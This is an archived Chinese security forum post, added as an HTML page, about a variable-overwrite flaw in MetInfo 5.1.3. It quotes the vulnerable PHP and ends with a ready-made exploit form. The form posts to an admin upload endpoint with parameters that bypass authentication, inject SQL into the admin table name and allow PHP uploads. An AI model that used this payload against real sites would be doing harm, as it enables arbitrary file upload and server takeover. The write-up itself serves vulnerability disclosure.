@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>MetInfo_v5.1.3任意文件上传漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>MetInfo_v5.1.3任意文件上传漏洞</h1>
+
+<div class="meta">
+
+作者：my5t3ry
+
+<br>
+
+发布时间：2013-05-24 20:37:20
+
+<br>
+
+浏览：10132
+
+&nbsp;&nbsp;
+
+评论：55
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">MetInfo_v5.1.3任意文件上传漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-05-24 20:37:20</span>
+<span class="meta_comments"><a href="articles-22947.html#comments">55</a></span>
+                        <span class="meta_author"><a href="members-profile-3168.html" title="my5t3ry" rel="author" class="article-meta-data"><i class="fa fa-user"></i>my5t3ry</a></span>
+                        <span class="meta_eyes">10132</span>
+                        <span class="meta_thumbs_up">5</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">MetInfo 23号发布了新版本5.1.5，修补了本文提到的漏洞，当然严格来说应该是任意变量覆盖漏洞....<br>
+ps：欢迎各种形式转载，首发t00ls.net<br>
+注：请勿利用本文内容从事一切非法活动，否则后果自负<br>
+author:my5t3ry<br>
+废话不多说，看代码：<div id="code0"><pre><code class="php">include\common.inc.php 20 - 39<br>
+<br>
+$db_settings = parse_ini_file(ROOTPATH.'config/config_db.php');<br>
+@extract($db_settings);<br>
+require_once ROOTPATH.'include/mysql_class.php';<br>
+$db = new dbmysql();<br>
+$db-&gt;dbconn($con_db_host,$con_db_id,$con_db_pass,$con_db_name);<br>
+define('MAGIC_QUOTES_GPC', get_magic_quotes_gpc());<br>
+isset($_REQUEST['GLOBALS']) &amp;&amp; exit('Access Error');<br>
+require_once ROOTPATH.'include/global.func.php';<br>
+foreach(array('_COOKIE', '_POST', '_GET') as $_request) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; foreach($$_request as $_key =&gt; $_value) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $_key{0} != '_' &amp;&amp; $$_key = daddslashes($_value);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}<br>
+$query="select * from {$tablepre}config where name='met_tablename' and lang='metinfo'";<br>
+$mettable=$db-&gt;get_one($query);<br>
+$mettables=explode('|',$mettable[value]);<br>
+foreach($mettables as $key=&gt;$val){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $tablename='met_'.$val;&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; $$tablename=$tablepre.$val;<br>
+}</code></pre></div>metinfo系统通过查询数据库的{$tablepre}config表，并将获取的结果通过foreach循环初始化表名变量，其中的<br>
+是通过代码<div id="code1"><pre><code class="php">$db_settings = parse_ini_file(ROOTPATH.'config/config_db.php');<br>
+@extract($db_settings);</code></pre></div>来初始化的，然后在系统中使用这样"SELECT * FROM $met_message where id=$id and lang='$lang'"的SQL查询数据库，<br>
+其中的$met_message变量就是前面foreach循环初始化的变量……<br>
+<br>
+我们可以覆盖$tablepre变量使表名初始化失败，进而提交表名变量.....<br>
+<br>
+我找了个后台的上传页面，通过覆盖变量绕过后台验证并且覆盖允许上传后缀列表，构造上传漏洞。<br>
+exp：<div id="code2"><pre><code class="xhtml">任意文件上传<br>
+&lt;form&nbsp;&nbsp;enctype="multipart/form-data" method="POST" name="myform" action="http://www.bksec.net/metinfo/admin/include/uploadify.php?tablepre=xx&amp;met_lang=met_lang&amp;lang=cn&amp;met_admin_table=met_admin_table%20where%20usertype=3%23&amp;metinfo_admin_id=1&amp;metinfo_admin_pass=2&amp;type=upfile&amp;met_file_format=jpg|pphphp"&gt;<br>
+&lt;input name="Filedata" type='file' size="20"&nbsp;&nbsp;&gt;<br>
+&lt;input type="submit" name="Submit" value="提交信息"&gt;<br>
+&lt;/form&gt;</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/31/68_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-3168.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">my5t3ry</span></a><span class="posts">27篇文章</span><span class="posts">294篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"><a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Fhi.baidu.com%2Fmy5t3ry" target="_blank">http://hi.baidu.com/my5t3ry</a></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
